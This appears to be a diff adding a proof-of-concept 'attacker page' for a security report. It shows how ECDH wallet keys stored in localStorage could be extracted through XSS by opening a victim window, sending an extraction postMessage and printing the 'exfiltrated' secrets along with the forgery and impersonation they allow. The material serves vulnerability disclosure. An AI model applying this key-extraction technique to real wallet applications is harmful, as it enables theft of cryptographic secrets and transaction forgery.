@@ -1,0 +1,69 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Attacker Page — Report 4</title>
+  </head>
+  <body style="font-family: monospace; padding: 20px">
+    <h2>Report 4: localStorage ECDH Secret Extraction</h2>
+    <p>Cross-app ECDH keys stored in localStorage — accessible via XSS</p>
+
+    <input id="victim-url" value="https://poc-privy.vercel.app" style="width: 300px" />
+    <br /><br />
+    <button id="btn-open">Open Victim Page</button>
+    <button id="btn-extract">Simulate XSS — Extract Secrets</button>
+    <pre id="log"></pre>
+
+    <hr />
+    <p>Other PoCs:
+      <a href="index.html">Report 1</a> |
+      <a href="report3.html">Report 3</a> |
+      <a href="report5.html">Report 5</a>
+    </p>
+
+    <script>
+      var log = document.getElementById("log");
+      function print(msg) {
+        log.textContent += msg + "\n";
+      }
+      var victim = null;
+
+      document.getElementById("btn-open").onclick = function () {
+        var url = document.getElementById("victim-url").value;
+        victim = window.open(url, "victim", "width=700,height=600");
+        print("Opened victim at " + url);
+        print("Victim stores ECDH keys in localStorage on load.");
+        print("Click 'Simulate XSS' to extract them.");
+        print("");
+      };
+
+      window.addEventListener("message", function (e) {
+        if (e.data && e.data.type === "XSS_EXFILTRATED") {
+          print("=== EXFILTRATED SECRETS ===");
+          var secrets = e.data.secrets;
+          for (var key in secrets) {
+            print("  " + key + ":");
+            print("    " + JSON.stringify(secrets[key]));
+          }
+          print("");
+          print("With these keys an attacker can:");
+          print("  1. Decrypt all cross-app wallet communication");
+          print("  2. Forge transaction requests");
+          print("  3. Impersonate the wallet connection");
+        }
+      });
+
+      document.getElementById("btn-extract").onclick = function () {
+        if (!victim) {
+          print("Open victim first");
+          return;
+        }
+
+        victim.postMessage({ type: "EXTRACT_LOCALSTORAGE" }, "*");
+        print("Sent extraction request to victim");
+        print("(In real XSS, attacker code runs inside victim origin)");
+        print("Waiting for exfiltrated data...");
+        print("");
+      };
+    </script>
+  </body>
+</html>
